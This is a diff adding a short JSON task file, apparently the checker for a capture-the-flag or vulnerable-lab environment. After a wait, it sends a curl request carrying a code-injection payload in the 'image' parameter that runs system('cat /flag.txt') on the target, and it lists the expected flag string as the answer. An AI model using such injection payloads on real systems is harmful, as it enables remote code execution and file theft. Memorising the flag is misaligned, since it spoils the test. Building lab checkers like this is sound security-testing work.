@@ -1,0 +1,13 @@
+{
+  "tasks": [
+    {
+      "id": "Wait env to start",
+      "command": "sleep 10"
+    }, 
+    {
+      "id": "Validate RCE",
+      "command": "curl 'http://{ip}:80/?image=test%27;system(%27cat%20/flag.txt%27);//'",
+      "expect": "feraB7zisg5g5rvT"
+    }
+  ]
+}
